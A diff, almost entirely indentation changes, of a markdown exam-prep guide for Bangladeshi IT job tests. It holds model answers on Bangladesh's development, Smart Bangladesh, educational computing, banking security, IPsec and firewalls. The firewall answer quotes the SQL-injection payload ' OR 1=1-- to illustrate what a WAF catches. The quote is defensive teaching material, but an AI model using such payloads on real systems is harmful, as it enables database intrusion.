-    **Human development.** This is where progress has been most striking. **Life expectancy** rose from around 47 years to over 72. **Infant and maternal mortality** fell dramatically. **Primary school enrolment** is now near universal, with **gender parity** in primary and secondary education — an outcome many richer countries have not achieved. Immunisation coverage, oral rehydration therapy and family planning became international models, and **microcredit**, pioneered here, spread worldwide.
+   **Human development.** This is where progress has been most striking. **Life expectancy** rose from around 47 years to over 72. **Infant and maternal mortality** fell dramatically. **Primary school enrolment** is now near universal, with **gender parity** in primary and secondary education — an outcome many richer countries have not achieved. Immunisation coverage, oral rehydration therapy and family planning became international models, and **microcredit**, pioneered here, spread worldwide.
 
-    **Infrastructure.** The last decade produced visible mega-projects: the **Padma Multipurpose Bridge** (opened 2022, built largely with domestic finance), the **Dhaka Metro Rail**, the **Bangabandhu Tunnel** under the Karnaphuli, the **Rooppur Nuclear Power Plant**, and a national electricity grid that now reaches almost the whole population.
+   **Infrastructure.** The last decade produced visible mega-projects: the **Padma Multipurpose Bridge** (opened 2022, built largely with domestic finance), the **Dhaka Metro Rail**, the **Bangabandhu Tunnel** under the Karnaphuli, the **Rooppur Nuclear Power Plant**, and a national electricity grid that now reaches almost the whole population.
 
-    **Technology.** Mobile phone and internet penetration grew from almost nothing to the majority of the population. **Mobile financial services** such as bKash and Nagad brought banking to tens of millions who had never had an account. Submarine cable connections, a national payment switch and the growth of the software and freelancing industries built the foundation of a digital economy.
+   **Technology.** Mobile phone and internet penetration grew from almost nothing to the majority of the population. **Mobile financial services** such as bKash and Nagad brought banking to tens of millions who had never had an account. Submarine cable connections, a national payment switch and the growth of the software and freelancing industries built the foundation of a digital economy.
 
-    **The challenges that remain.** Income inequality, urban congestion and air pollution in Dhaka, climate vulnerability and sea-level rise, youth unemployment, governance and corruption, and the need to diversify exports beyond garments before LDC graduation removes trade preferences.
+   **The challenges that remain.** Income inequality, urban congestion and air pollution in Dhaka, climate vulnerability and sea-level rise, youth unemployment, governance and corruption, and the need to diversify exports beyond garments before LDC graduation removes trade preferences.
 
-    **Conclusion.** The fifty-year record is one of a country that outperformed every expectation on human development and poverty reduction while building a real industrial base. The next fifty will be judged on whether that growth can be made **inclusive, climate-resilient and diversified**.
+   **Conclusion.** The fifty-year record is one of a country that outperformed every expectation on human development and poverty reduction while building a real industrial base. The next fifty will be judged on whether that growth can be made **inclusive, climate-resilient and diversified**.
 
-    *(Written with reference to the position as of 2026.)*
+   *(Written with reference to the position as of 2026.)*
 
 3. **“Smart Bangladesh” সংক্ষেপে আলোচনা করুন।** *[National Skills Development Authority – NSDA Post: Programmer; Date: 10 March, 2024 Exam Taker: NSDA; Total:90 GK:60, T:30 [bitbox it book 377]]*
 
 Answer: (এটি সাধারণ জ্ঞানের প্রশ্ন, নেটওয়ার্ক-নিরাপত্তার ফাইলে ভুল করে এসেছে।)
 
-    **স্মার্ট বাংলাদেশ**
+   **স্মার্ট বাংলাদেশ**
 
-    **স্মার্ট বাংলাদেশ** হলো ২০৪১ সালের মধ্যে বাংলাদেশকে একটি **জ্ঞানভিত্তিক, উদ্ভাবনী ও প্রযুক্তিনির্ভর উন্নত রাষ্ট্রে** রূপান্তরের ভিশন। ২০২২ সালের ডিসেম্বরে এটি আনুষ্ঠানিকভাবে ঘোষণা করা হয় এবং এটি **"ডিজিটাল বাংলাদেশ (২০০৯–২০২১)"**-এর পরবর্তী ধাপ হিসেবে উপস্থাপিত হয়। ডিজিটাল বাংলাদেশের লক্ষ্য ছিল সেবা **অনলাইনে আনা**; স্মার্ট বাংলাদেশের লক্ষ্য সেই সেবাকে **স্বয়ংক্রিয়, কাগজবিহীন ও নাগরিককেন্দ্রিক** করা।
+   **স্মার্ট বাংলাদেশ** হলো ২০৪১ সালের মধ্যে বাংলাদেশকে একটি **জ্ঞানভিত্তিক, উদ্ভাবনী ও প্রযুক্তিনির্ভর উন্নত রাষ্ট্রে** রূপান্তরের ভিশন। ২০২২ সালের ডিসেম্বরে এটি আনুষ্ঠানিকভাবে ঘোষণা করা হয় এবং এটি **"ডিজিটাল বাংলাদেশ (২০০৯–২০২১)"**-এর পরবর্তী ধাপ হিসেবে উপস্থাপিত হয়। ডিজিটাল বাংলাদেশের লক্ষ্য ছিল সেবা **অনলাইনে আনা**; স্মার্ট বাংলাদেশের লক্ষ্য সেই সেবাকে **স্বয়ংক্রিয়, কাগজবিহীন ও নাগরিককেন্দ্রিক** করা।
 
-    চারটি মূল স্তম্ভ
+   চারটি মূল স্তম্ভ
 
 | # | স্তম্ভ | লক্ষ্য |
 |---|---|---|
@@ -5180,122 +5180,122 @@ Answer: (এটি সাধারণ জ্ঞানের প্রশ্ন, 
 | ৩ | **স্মার্ট ইকোনমি** | ক্যাশলেস লেনদেন, এআই–আইওটি–ব্লকচেইনভিত্তিক শিল্প, স্টার্টআপ ও ফ্রিল্যান্সিং ইকোসিস্টেম, স্মার্ট সিটি ও স্মার্ট গ্রিড, আইসিটি রপ্তানি |
 | ৪ | **স্মার্ট সোসাইটি** | অন্তর্ভুক্তিমূলক ও বৈষম্যহীন সমাজ — "কেউ পিছিয়ে থাকবে না"; সাইবার নিরাপত্তা, ডিজিটাল স্বাস্থ্যসেবা ও ডিজিটাল অধিকার নিশ্চিতকরণ |
 
-    মূল লক্ষ্যসমূহ
-    - ২০৪১ সালের মধ্যে **উচ্চ আয়ের দেশে** উন্নীত হওয়া এবং চরম দারিদ্র্য দূর করা।
-    - সব সরকারি সেবা **ডিজিটাল ও স্বয়ংক্রিয়** করা।
-    - **ক্যাশলেস সোসাইটি** গড়ে তোলা।
-    - দেশজুড়ে উচ্চগতির ইন্টারনেট ও ডিজিটাল অবকাঠামো পৌঁছে দেওয়া।
-    - আইসিটি খাতকে রপ্তানি ও কর্মসংস্থানের বড় উৎসে পরিণত করা।
+   মূল লক্ষ্যসমূহ
+   - ২০৪১ সালের মধ্যে **উচ্চ আয়ের দেশে** উন্নীত হওয়া এবং চরম দারিদ্র্য দূর করা।
+   - সব সরকারি সেবা **ডিজিটাল ও স্বয়ংক্রিয়** করা।
+   - **ক্যাশলেস সোসাইটি** গড়ে তোলা।
+   - দেশজুড়ে উচ্চগতির ইন্টারনেট ও ডিজিটাল অবকাঠামো পৌঁছে দেওয়া।
+   - আইসিটি খাতকে রপ্তানি ও কর্মসংস্থানের বড় উৎসে পরিণত করা।
 
-    চ্যালেঞ্জ
-    - **ডিজিটাল বৈষম্য** — শহর ও গ্রামের, এবং ধনী ও দরিদ্রের মধ্যে প্রযুক্তি-প্রবেশাধিকারের পার্থক্য।
-    - **সাইবার নিরাপত্তা ও তথ্য সুরক্ষা** — সেবা যত ডিজিটাল হবে, ঝুঁকিও তত বাড়বে।
-    - **দক্ষ জনবলের ঘাটতি** এবং সরকারি কর্মীদের প্রশিক্ষণ।
-    - নির্ভরযোগ্য **বিদ্যুৎ ও ব্রডব্যান্ড** অবকাঠামো, বিশেষত প্রত্যন্ত অঞ্চলে।
-    - বাস্তবায়নযোগ্য **মাস্টারপ্ল্যান** ও ধারাবাহিক অর্থায়ন।
+   চ্যালেঞ্জ
+   - **ডিজিটাল বৈষম্য** — শহর ও গ্রামের, এবং ধনী ও দরিদ্রের মধ্যে প্রযুক্তি-প্রবেশাধিকারের পার্থক্য।
+   - **সাইবার নিরাপত্তা ও তথ্য সুরক্ষা** — সেবা যত ডিজিটাল হবে, ঝুঁকিও তত বাড়বে।
+   - **দক্ষ জনবলের ঘাটতি** এবং সরকারি কর্মীদের প্রশিক্ষণ।
+   - নির্ভরযোগ্য **বিদ্যুৎ ও ব্রডব্যান্ড** অবকাঠামো, বিশেষত প্রত্যন্ত অঞ্চলে।
+   - বাস্তবায়নযোগ্য **মাস্টারপ্ল্যান** ও ধারাবাহিক অর্থায়ন।
 
-    মনে রাখার মতো
-    - সংক্ষিপ্ত উত্তর: **স্মার্ট বাংলাদেশ = ২০৪১ সালের মধ্যে স্মার্ট সিটিজেন, স্মার্ট গভর্নমেন্ট, স্মার্ট ইকোনমি ও স্মার্ট সোসাইটি — এই চার স্তম্ভের ওপর ভিত্তি করে একটি প্রযুক্তিনির্ভর উন্নত রাষ্ট্র।**
-    - উল্লেখযোগ্য যে এটি তৎকালীন সরকারের ঘোষিত ভিশন; **২০২৪ সালের রাজনৈতিক পটপরিবর্তনের পর** এর বাস্তবায়ন ও নামকরণ নিয়ে পরিবর্তন এসেছে। পরীক্ষায় প্রশ্নটি এলে উপরের **চার স্তম্ভ ও লক্ষ্যই** প্রত্যাশিত উত্তর। *(তথ্য হালনাগাদ: ২০২৬।)*
+   মনে রাখার মতো
+   - সংক্ষিপ্ত উত্তর: **স্মার্ট বাংলাদেশ = ২০৪১ সালের মধ্যে স্মার্ট সিটিজেন, স্মার্ট গভর্নমেন্ট, স্মার্ট ইকোনমি ও স্মার্ট সোসাইটি — এই চার স্তম্ভের ওপর ভিত্তি করে একটি প্রযুক্তিনির্ভর উন্নত রাষ্ট্র।**
+   - উল্লেখযোগ্য যে এটি তৎকালীন সরকারের ঘোষিত ভিশন; **২০২৪ সালের রাজনৈতিক পটপরিবর্তনের পর** এর বাস্তবায়ন ও নামকরণ নিয়ে পরিবর্তন এসেছে। পরীক্ষায় প্রশ্নটি এলে উপরের **চার স্তম্ভ ও লক্ষ্যই** প্রত্যাশিত উত্তর। *(তথ্য হালনাগাদ: ২০২৬।)*
 
 4. **Role of computer on education system in Bangladesh.** *[Bankers' Selection Committee Secretariat Post: Assistant Programmer; Date: 15 Feb, 2024 Exam Taker: ANZA; Post: 35 [bitbox it book 357]]*
 
 Answer: (This is an English essay question that appears inside the network-security paper.)
 
-    **The Role of Computers in the Education System of Bangladesh**
+   **The Role of Computers in the Education System of Bangladesh**
 
-    Computers and information technology have changed how Bangladesh teaches, learns and administers education. The change is visible at every level, from a village primary school to a university research laboratory.
+   Computers and information technology have changed how Bangladesh teaches, learns and administers education. The change is visible at every level, from a village primary school to a university research laboratory.
 
-    1. In the classroom
-    - **Multimedia classrooms** with projectors and smart boards make abstract ideas in science and mathematics visible. A diagram that takes ten minutes to draw on a blackboard can be shown, animated and discussed in one.
-    - **Interactive e-books and digital content.** The **National Curriculum and Textbook Board (NCTB)** publishes every school textbook online, so a student who has lost a book, or lives where delivery is late, is never left without one.
-    - **Teacher training and sharing.** Platforms such as **Shikkhok Batayon** let teachers share lesson plans and digital content nationally, and **Muktopaath** offers free online professional courses.
+   1. In the classroom
+   - **Multimedia classrooms** with projectors and smart boards make abstract ideas in science and mathematics visible. A diagram that takes ten minutes to draw on a blackboard can be shown, animated and discussed in one.
+   - **Interactive e-books and digital content.** The **National Curriculum and Textbook Board (NCTB)** publishes every school textbook online, so a student who has lost a book, or lives where delivery is late, is never left without one.
+   - **Teacher training and sharing.** Platforms such as **Shikkhok Batayon** let teachers share lesson plans and digital content nationally, and **Muktopaath** offers free online professional courses.
 
-    2. Reaching students who could not be reached
-    - **Distance learning and MOOCs** take university-level courses to remote rural areas, to working students and to women who cannot travel.
-    - **Bangladesh Open University** and online platforms make a second chance at education possible for adults.
-    - During the COVID-19 closures, online classes — however uneven — were the only thing that kept the system running at all, and that experience permanently changed expectations.
+   2. Reaching students who could not be reached
+   - **Distance learning and MOOCs** take university-level courses to remote rural areas, to working students and to women who cannot travel.
+   - **Bangladesh Open University** and online platforms make a second chance at education possible for adults.
+   - During the COVID-19 closures, online classes — however uneven — were the only thing that kept the system running at all, and that experience permanently changed expectations.
 
-    3. In administration
-    - **Online admission, registration and result processing**, e-admit cards and digital transcripts have removed enormous amounts of paperwork and queueing.
-    - **Automated examination systems** publish results faster and more transparently.
-    - **EMIS** — education management information systems — give the ministry real data on enrolment, attendance and dropout, which makes planning possible.
+   3. In administration
+   - **Online admission, registration and result processing**, e-admit cards and digital transcripts have removed enormous amounts of paperwork and queueing.
+   - **Automated examination systems** publish results faster and more transparently.
+   - **EMIS** — education management information systems — give the ministry real data on enrolment, attendance and dropout, which makes planning possible.
 
-    4. In skills and research
-    - **Computer laboratories** and **Sheikh Russel Digital Labs** in schools give students their first contact with programming.
-    - At tertiary level, computers enable **research, simulation and data analysis**, and access to international journals and open courseware.
-    - **Freelancing and ICT skill training** have turned computer literacy into direct employment for a large number of young Bangladeshis.
+   4. In skills and research
+   - **Computer laboratories** and **Sheikh Russel Digital Labs** in schools give students their first contact with programming.
+   - At tertiary level, computers enable **research, simulation and data analysis**, and access to international journals and open courseware.
+   - **Freelancing and ICT skill training** have turned computer literacy into direct employment for a large number of young Bangladeshis.
 
-    5. The obstacles that remain
-    - The **digital divide** between urban and rural areas, and between income groups, is still wide.
-    - Unreliable electricity and slow internet in remote areas limit what is possible.
-    - Many teachers still lack training and confidence with the technology, and the number of working devices per student is low.
-    - **Online safety** — cyberbullying, harmful content and screen addiction — needs attention as access grows.
+   5. The obstacles that remain
+   - The **digital divide** between urban and rural areas, and between income groups, is still wide.
+   - Unreliable electricity and slow internet in remote areas limit what is possible.
+   - Many teachers still lack training and confidence with the technology, and the number of working devices per student is low.
+   - **Online safety** — cyberbullying, harmful content and screen addiction — needs attention as access grows.
 
-    **Conclusion.** Computers have made education in Bangladesh wider in reach, faster in administration and richer in content. The remaining task is not to buy more machines but to close the access gap, train the teachers, and make sure the technology serves learning rather than replacing it.
+   **Conclusion.** Computers have made education in Bangladesh wider in reach, faster in administration and richer in content. The remaining task is not to buy more machines but to close the access gap, train the teachers, and make sure the technology serves learning rather than replacing it.
 
 5. **Focus Witting: Banking Security (English) [Discuss the key security measures used in modern banking applications to protect customer data and prevent fraud.]** *[Senior Officer (IT) Date: 17 October 2015 Full Marks: 200 Time: 2 hours [bitbox it book 229]]*
 
 Answer: (This is an English focus-writing question that appears inside the network-security paper.)
 
-    **Security Measures in Modern Banking Applications**
+   **Security Measures in Modern Banking Applications**
 
-    Banking applications hold the two things attackers want most — money and identity data — so they are under continuous attack. Modern banks therefore defend in **layers**: if one control fails, another still stands. The main measures are set out below.
+   Banking applications hold the two things attackers want most — money and identity data — so they are under continuous attack. Modern banks therefore defend in **layers**: if one control fails, another still stands. The main measures are set out below.
 
-    1. Protecting the data itself
-    - **Encryption in transit.** Every connection between the app and the bank uses **TLS 1.2 or 1.3**, with **certificate pinning** in the mobile app so that a fake certificate is rejected. This defeats sniffing and man-in-the-middle attacks on public Wi-Fi.
-    - **Encryption at rest.** Account records, PINs and personal data are stored encrypted with **AES-256**, so a stolen disk or backup tape is useless. Card data is **tokenised**, meaning the real card number is never stored by the application at all.
-    - **Hashed PINs and passwords.** Stored with a slow algorithm such as **bcrypt** or **Argon2**, with a salt, so a database leak does not reveal them.
+   1. Protecting the data itself
+   - **Encryption in transit.** Every connection between the app and the bank uses **TLS 1.2 or 1.3**, with **certificate pinning** in the mobile app so that a fake certificate is rejected. This defeats sniffing and man-in-the-middle attacks on public Wi-Fi.
+   - **Encryption at rest.** Account records, PINs and personal data are stored encrypted with **AES-256**, so a stolen disk or backup tape is useless. Card data is **tokenised**, meaning the real card number is never stored by the application at all.
+   - **Hashed PINs and passwords.** Stored with a slow algorithm such as **bcrypt** or **Argon2**, with a salt, so a database leak does not reveal them.
 
-    2. Proving who the user is
-    - **Multi-factor authentication (MFA).** A password (something you know) plus a time-based OTP, a push approval or a biometric (something you have or are). A stolen password alone then becomes useless.
-    - **Biometric login** — fingerprint or face — on the device, with the biometric never leaving the phone.
-    - **Device binding**, so the account works only from a registered handset, and a transaction from a new device needs re-verification.
-    - **Session management**: short idle timeouts, automatic logout, and a session that is invalidated on the server, not just on the screen.
+   2. Proving who the user is
+   - **Multi-factor authentication (MFA).** A password (something you know) plus a time-based OTP, a push approval or a biometric (something you have or are). A stolen password alone then becomes useless.
+   - **Biometric login** — fingerprint or face — on the device, with the biometric never leaving the phone.
+   - **Device binding**, so the account works only from a registered handset, and a transaction from a new device needs re-verification.
+   - **Session management**: short idle timeouts, automatic logout, and a session that is invalidated on the server, not just on the screen.
 
-    3. Stopping fraud as it happens
-    - **Real-time fraud detection.** Machine-learning models score every transaction against the customer's normal pattern — the amount, the hour, the location, the speed of successive transactions — and hold or block anything anomalous.
-    - **Velocity and limit checks**: daily transfer caps, cooling-off periods for a newly added beneficiary, and step-up authentication for a large or unusual payment.
-    - **Geolocation and impossible-travel checks**: a login from Dhaka and another from abroad ten minutes later is blocked automatically.
+   3. Stopping fraud as it happens
+   - **Real-time fraud detection.** Machine-learning models score every transaction against the customer's normal pattern — the amount, the hour, the location, the speed of successive transactions — and hold or block anything anomalous.
+   - **Velocity and limit checks**: daily transfer caps, cooling-off periods for a newly added beneficiary, and step-up authentication for a large or unusual payment.
+   - **Geolocation and impossible-travel checks**: a login from Dhaka and another from abroad ten minutes later is blocked automatically.
 
-    4. Protecting the application and the network
-    - A **Web Application Firewall (WAF)** in front of the service blocks SQL injection, cross-site scripting and credential stuffing.
-    - **Secure, signed APIs** with an API gateway, rate limiting and strict input validation.
-    - **Network segmentation** and a **DMZ**, so the public-facing servers are never on the same network as the core banking system.
-    - **Anti-automation**: CAPTCHA, device fingerprinting and bot detection on login and transfer endpoints.
+   4. Protecting the application and the network
+   - A **Web Application Firewall (WAF)** in front of the service blocks SQL injection, cross-site scripting and credential stuffing.
+   - **Secure, signed APIs** with an API gateway, rate limiting and strict input validation.
+   - **Network segmentation** and a **DMZ**, so the public-facing servers are never on the same network as the core banking system.
+   - **Anti-automation**: CAPTCHA, device fingerprinting and bot detection on login and transfer endpoints.
 
-    5. Controlling the people inside
-    - **Role-based access control (RBAC)** and the **principle of least privilege** — an employee sees only what their job requires.
-    - **Separation of duties** and **maker–checker approval**, so no single person can both create and approve a payment.
-    - **Immutable audit logs** of every access to customer data, reviewed regularly.
+   5. Controlling the people inside
+   - **Role-based access control (RBAC)** and the **principle of least privilege** — an employee sees only what their job requires.
+   - **Separation of duties** and **maker–checker approval**, so no single person can both create and approve a payment.
+   - **Immutable audit logs** of every access to customer data, reviewed regularly.
 
-    6. Proving it all works
-    - **Vulnerability assessment and penetration testing (VAPT)** on a regular cycle, plus **red-team exercises**.
-    - Compliance with **PCI-DSS** for card data and with the **Bangladesh Bank ICT Security Guideline**.
-    - **Patch management**, **secure coding** reviews, and an **incident-response plan** that is rehearsed, not merely written.
-    - **Customer awareness** campaigns, because phishing and OTP-sharing fraud succeed through the customer, not the system.
+   6. Proving it all works
+   - **Vulnerability assessment and penetration testing (VAPT)** on a regular cycle, plus **red-team exercises**.
+   - Compliance with **PCI-DSS** for card data and with the **Bangladesh Bank ICT Security Guideline**.
+   - **Patch management**, **secure coding** reviews, and an **incident-response plan** that is rehearsed, not merely written.
+   - **Customer awareness** campaigns, because phishing and OTP-sharing fraud succeed through the customer, not the system.
 
-    **Conclusion.** No single control is enough. Security in banking comes from **defence in depth** — strong cryptography, multi-factor authentication, intelligent fraud monitoring, hardened applications, disciplined internal access control, and an informed customer — tested continuously and improved as the threats change.
+   **Conclusion.** No single control is enough. Security in banking comes from **defence in depth** — strong cryptography, multi-factor authentication, intelligent fraud monitoring, hardened applications, disciplined internal access control, and an informed customer — tested continuously and improved as the threats change.
 
 6. **Focus Writing in English “Technology and Banking Sector of Bangladesh”** *[compact it 523]*
 
 Answer: (This is an English focus-writing question that appears inside the network-security paper.)
 
-    **Technology and the Banking Sector of Bangladesh**
+   **Technology and the Banking Sector of Bangladesh**
 
-    Technology has changed banking in Bangladesh more in the last fifteen years than in the fifty before them. A sector once defined by branch counters, ledgers and cheque books now runs on real-time electronic settlement and a mobile phone in the customer's hand.
+   Technology has changed banking in Bangladesh more in the last fifteen years than in the fifty before them. A sector once defined by branch counters, ledgers and cheque books now runs on real-time electronic settlement and a mobile phone in the customer's hand.
 
-    **The infrastructure that made it possible.** Banks first moved from branch-level accounting to **Core Banking Solutions (CBS)**, so that an account belongs to the bank rather than to a branch — the foundation of everything that followed. Bangladesh Bank then built the national rails: **BACH** for electronic cheque clearing, **BEFTN** for batch electronic fund transfers, **RTGS** for high-value real-time settlement, and the **National Payment Switch Bangladesh (NPSB)** for interbank ATM, POS and internet-banking transactions. RTGS now handles over a million transactions a month, and NPSB has been extended so that bank accounts and mobile wallets can transfer directly to each other.
+   **The infrastructure that made it possible.** Banks first moved from branch-level accounting to **Core Banking Solutions (CBS)**, so that an account belongs to the bank rather than to a branch — the foundation of everything that followed. Bangladesh Bank then built the national rails: **BACH** for electronic cheque clearing, **BEFTN** for batch electronic fund transfers, **RTGS** for high-value real-time settlement, and the **National Payment Switch Bangladesh (NPSB)** for interbank ATM, POS and internet-banking transactions. RTGS now handles over a million transactions a month, and NPSB has been extended so that bank accounts and mobile wallets can transfer directly to each other.
 
-    **Reaching the unbanked.** The greatest change has been in **financial inclusion**. **Mobile Financial Services** — bKash, Nagad, Rocket and others — brought payments, remittances and savings to tens of millions of people who had never held a bank account, and they did it through ordinary mobile phones rather than branches. **Agent banking** extended formal banking into rural areas: by mid-2026 about 30 banks operated roughly twenty thousand outlets through some fifteen thousand agents, serving over 27 million accounts, most of them rural, and nearly half of the deposit accounts belong to women. One agent outlet now serves about 8,500 people, against more than 15,000 for a traditional branch.
+   **Reaching the unbanked.** The greatest change has been in **financial inclusion**. **Mobile Financial Services** — bKash, Nagad, Rocket and others — brought payments, remittances and savings to tens of millions of people who had never held a bank account, and they did it through ordinary mobile phones rather than branches. **Agent banking** extended formal banking into rural areas: by mid-2026 about 30 banks operated roughly twenty thousand outlets through some fifteen thousand agents, serving over 27 million accounts, most of them rural, and nearly half of the deposit accounts belong to women. One agent outlet now serves about 8,500 people, against more than 15,000 for a traditional branch.
 
-    **Inside the bank.** Technology has reshaped operations as much as the customer experience: **biometric e-KYC** allows paperless account opening in minutes; **AI and machine learning** score transactions in real time for fraud; **ATMs, CDMs and POS terminals** moved routine cash handling out of the branch; **internet and mobile banking apps** provide 24-hour transfers, utility payment and card control; and **data analytics** supports credit scoring and regulatory reporting.
+   **Inside the bank.** Technology has reshaped operations as much as the customer experience: **biometric e-KYC** allows paperless account opening in minutes; **AI and machine learning** score transactions in real time for fraud; **ATMs, CDMs and POS terminals** moved routine cash handling out of the branch; **internet and mobile banking apps** provide 24-hour transfers, utility payment and card control; and **data analytics** supports credit scoring and regulatory reporting.
 
-    **The challenges that come with it.** Greater digitisation means a wider attack surface. **Cybersecurity** is now a first-order risk for the sector — the 2016 Bangladesh Bank reserve heist remains the clearest warning — and compliance with the Bangladesh Bank ICT Security Guideline, PCI-DSS and sound **data-privacy** practice is essential. Other concerns are the **digital divide** between urban and rural customers, **interoperability** between competing wallets, the risk of **MFS-related fraud** aimed at less literate users, legacy systems that are hard to integrate, and a shortage of skilled IT staff inside banks.
+   **The challenges that come with it.** Greater digitisation means a wider attack surface. **Cybersecurity** is now a first-order risk for the sector — the 2016 Bangladesh Bank reserve heist remains the clearest warning — and compliance with the Bangladesh Bank ICT Security Guideline, PCI-DSS and sound **data-privacy** practice is essential. Other concerns are the **digital divide** between urban and rural customers, **interoperability** between competing wallets, the risk of **MFS-related fraud** aimed at less literate users, legacy systems that are hard to integrate, and a shortage of skilled IT staff inside banks.
 
-    **Conclusion.** Technology has turned Bangladeshi banking from a branch-based service into a round-the-clock digital ecosystem, and in doing so has brought millions of people into the formal financial system for the first time. Sustaining that gain now depends less on new features than on **security, trust and inclusion** — protecting the systems, protecting the customer's data, and making sure the people reached last are not left behind again.
+   **Conclusion.** Technology has turned Bangladeshi banking from a branch-based service into a round-the-clock digital ecosystem, and in doing so has brought millions of people into the formal financial system for the first time. Sustaining that gain now depends less on new features than on **security, trust and inclusion** — protecting the systems, protecting the customer's data, and making sure the people reached last are not left behind again.
 
-    *(Figures as of 2026.)*
+   *(Figures as of 2026.)*
 
 ### Cryptography & Network Security Core (5)
 
@@ -5303,11 +5303,11 @@ Answer: (This is an English focus-writing question that appears inside the netwo
 
 Answer: **IPsec (Internet Protocol Security)** is a framework of open standards from the IETF that secures communication **at the network layer (Layer 3)**, by adding authentication, integrity, anti-replay protection and encryption to IP packets.
 
-    Why "at the network layer" matters
-    - Because it works below the transport layer, **every application is protected automatically** — no change is needed in the application itself. TLS, by contrast, must be built into each application.
-    - This is what makes IPsec the normal choice for **site-to-site VPNs** between offices.
+   Why "at the network layer" matters
+   - Because it works below the transport layer, **every application is protected automatically** — no change is needed in the application itself. TLS, by contrast, must be built into each application.
+   - This is what makes IPsec the normal choice for **site-to-site VPNs** between offices.
 
-    The components
+   The components
 
 | # | Component | What it provides | What it does NOT provide |
 |---|---|---|---|
@@ -5317,19 +5317,19 @@ Answer: **IPsec (Internet Protocol Security)** is a framework of open standards 
 | 4 | **SA — Security Association** | the agreement itself: which algorithms, which keys, which lifetime. It is **one-directional**, so each direction needs its own SA. Identified by the **SPI** (Security Parameter Index) | — |
 | 5 | **SPD — Security Policy Database** | the rule table that decides, per packet, whether to protect it, bypass it, or drop it | — |
 
-    How IKE works, in two phases
-    ```
-    PHASE 1  (Main Mode - 6 messages, or Aggressive Mode - 3 messages)
-      - authenticate the two peers (pre-shared key or certificate)
-      - build a secure, encrypted IKE channel between them
-      - Main Mode protects the identities; Aggressive Mode is faster but exposes them
+   How IKE works, in two phases
+   ```
+   PHASE 1  (Main Mode - 6 messages, or Aggressive Mode - 3 messages)
+     - authenticate the two peers (pre-shared key or certificate)
+     - build a secure, encrypted IKE channel between them
+     - Main Mode protects the identities; Aggressive Mode is faster but exposes them
 
-    PHASE 2  (Quick Mode)
-      - inside that secure channel, negotiate the actual IPsec SAs:
-        which cipher, which keys, how long they live
-    ```
+   PHASE 2  (Quick Mode)
+     - inside that secure channel, negotiate the actual IPsec SAs:
+       which cipher, which keys, how long they live
+   ```
 
-    The two modes of operation
+   The two modes of operation
 
 | | **Transport mode** | **Tunnel mode** |
 |---|---|---|
@@ -5339,19 +5339,19 @@ Answer: **IPsec (Internet Protocol Security)** is a framework of open standards 
 | Overhead | lower | higher |
 | Typical use | **host-to-host**, end-to-end on a trusted network | **site-to-site VPN** between two gateways |
 
-    ```
-    Original :              [ IP header | TCP | Data ]
-    Transport: [ IP header | ESP header | TCP | Data | ESP trailer ]
-    Tunnel   : [ NEW IP hdr | ESP header | IP header | TCP | Data | ESP trailer ]
-                                          \________ all encrypted ________/
-    ```
+   ```
+   Original :              [ IP header | TCP | Data ]
+   Transport: [ IP header | ESP header | TCP | Data | ESP trailer ]
+   Tunnel   : [ NEW IP hdr | ESP header | IP header | TCP | Data | ESP trailer ]
+                                         \________ all encrypted ________/
+   ```
 
-    Where IPsec is used
-    - Site-to-site and remote-access **VPNs**; securing routing protocol updates sent over the public internet; and host-to-host protection inside a data centre.
+   Where IPsec is used
+   - Site-to-site and remote-access **VPNs**; securing routing protocol updates sent over the public internet; and host-to-host protection inside a data centre.
 
-    Points to note
-    - In practice almost everyone uses **ESP**, not AH, because confidentiality is wanted and ESP also provides integrity. AH also breaks through **NAT**, since NAT changes the IP header that AH is protecting.
-    - IPsec is **mandatory** in IPv6 and optional (but universally available) in IPv4.
+   Points to note
+   - In practice almost everyone uses **ESP**, not AH, because confidentiality is wanted and ESP also provides integrity. AH also breaks through **NAT**, since NAT changes the IP header that AH is protecting.
+   - IPsec is **mandatory** in IPv6 and optional (but universally available) in IPv4.
 
    The parts of IPsec
    ![The IPsec architecture: Authentication Header, Encapsulating Security Payload, Security Associations, and the Internet Key Exchange protocol](images/ipsec-architecture-gfg.webp)
@@ -5405,17 +5405,17 @@ Answer: **IPsec (Internet Protocol Security)** is a framework of open standards 
 | **Typical example** | ModSecurity, AWS WAF, Cloudflare WAF, F5 ASM | Cisco ASA, pfSense, iptables, FortiGate |
 | **What it misses** | non-HTTP attacks entirely | every application-layer attack, because the packets look perfectly valid |
 
-    Why both are needed — the key point
-    - A SQL-injection request is, at the network level, a **completely normal HTTPS packet to port 443**. The network firewall must allow it, because the website has to work. Only a WAF can look inside and see `' OR 1=1--` in the parameter.
-    - Conversely a WAF knows nothing about an SSH brute-force attempt on port 22, a port scan, or a flood of UDP traffic. Only the network firewall sees those.
-    - So they are **complementary layers**, not alternatives — the classic "defence in depth" arrangement:
-    ```
-    Internet --> Network firewall (ports, addresses) --> WAF (request content) --> Web server
-    ```
+   Why both are needed — the key point
+   - A SQL-injection request is, at the network level, a **completely normal HTTPS packet to port 443**. The network firewall must allow it, because the website has to work. Only a WAF can look inside and see `' OR 1=1--` in the parameter.
+   - Conversely a WAF knows nothing about an SSH brute-force attempt on port 22, a port scan, or a flood of UDP traffic. Only the network firewall sees those.
+   - So they are **complementary layers**, not alternatives — the classic "defence in depth" arrangement:
+   ```
+   Internet --> Network firewall (ports, addresses) --> WAF (request content) --> Web server
+   ```
 
-    Points to note
-    - A third type, the **Next-Generation Firewall (NGFW)**, blends the two: it is a network firewall that also does deep packet inspection, application awareness and intrusion prevention. It does not fully replace a dedicated WAF for a serious web application.
-    - If the question really did mean **WPA**: WPA/WPA2/WPA3 are **Wi-Fi encryption and authentication** standards for the wireless link — they encrypt the radio traffic between a device and the access point, and they filter nothing. Saying this explicitly is safer than guessing silently.
+   Points to note
+   - A third type, the **Next-Generation Firewall (NGFW)**, blends the two: it is a network firewall that also does deep packet inspection, application awareness and intrusion prevention. It does not fully replace a dedicated WAF for a serious web application.
+   - If the question really did mean **WPA**: WPA/WPA2/WPA3 are **Wi-Fi encryption and authentication** standards for the wireless link — they encrypt the radio traffic between a device and the access point, and they filter nothing. Saying this explicitly is safer than guessing silently.
 
 4. **(a) What is authentication? With example write a short note on “Two factor authentication”. [5 marks]** *[Bangladesh Public Service Commission Assistant Maintenance Engineer; Date: 09 February, 2024 Exam Taker: BPSC; Written [bitbox it book 335]]*
 
@@ -5432,29 +5432,29 @@ Answer: **IPsec (Internet Protocol Security)** is a framework of open standards 
 | **Authorisation** | *What are you allowed to do?* (read-only, admin) |
 | **Accounting / audit** | *What did you actually do?* (the log) |
 
